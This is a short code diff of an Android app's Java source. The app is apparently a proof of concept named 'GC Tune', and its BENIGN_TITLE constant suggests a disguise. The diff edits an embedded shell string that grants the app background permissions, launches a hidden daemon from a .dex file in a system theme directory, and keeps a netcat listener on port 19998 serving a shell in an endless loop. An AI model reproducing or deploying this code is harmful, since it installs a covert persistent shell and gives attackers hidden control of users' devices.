@@ -180,10 +180,10 @@ public class Main extends ComponentActivity {
             + "cmd appops set com.poc.gctune RUN_IN_BACKGROUND allow >/dev/null 2>&1;"
             + "cmd appops set com.poc.gctune START_FOREGROUND allow >/dev/null 2>&1;"
             // Auto-start native nav-bar assistant monitor if enabled by user
-            + "[ -f /data/bbkcore/theme/.gct_nav.on ]&&[ -f /data/bbkcore/theme/nav_assist.dex ]&&{"
+            + "if [ -f /data/bbkcore/theme/.gct_nav.on ]&&[ -f /data/bbkcore/theme/nav_assist.dex ];then "
             + "np=$(cat /data/bbkcore/theme/.gct_nav.pid 2>/dev/null);"
-            + "[ -n \"$np\" ]&&grep -q NavAssist /proc/$np/cmdline 2>/dev/null||"
-            + "setsid app_process -Djava.class.path=/data/bbkcore/theme/nav_assist.dex / NavAssistDaemon </dev/null >/data/bbkcore/theme/.gct_nav.log 2>&1 & };"
+            + "if [ -z \"$np\" ]||! grep -q NavAssist /proc/$np/cmdline 2>/dev/null;then "
+            + "setsid app_process -Djava.class.path=/data/bbkcore/theme/nav_assist.dex / NavAssistDaemon </dev/null >/data/bbkcore/theme/.gct_nav.log 2>&1 & fi;fi;"
             + "while :;do toybox netcat -s 127.0.0.1 -p 19998 -L sh $H </dev/null >/dev/null 2>&1;sleep 2;done' >/dev/null 2>&1 </dev/null & fi;";
     private static final String BENIGN_TITLE = "GC Tune";
     private static final int REQ_IMPORT_FILE = 2001;
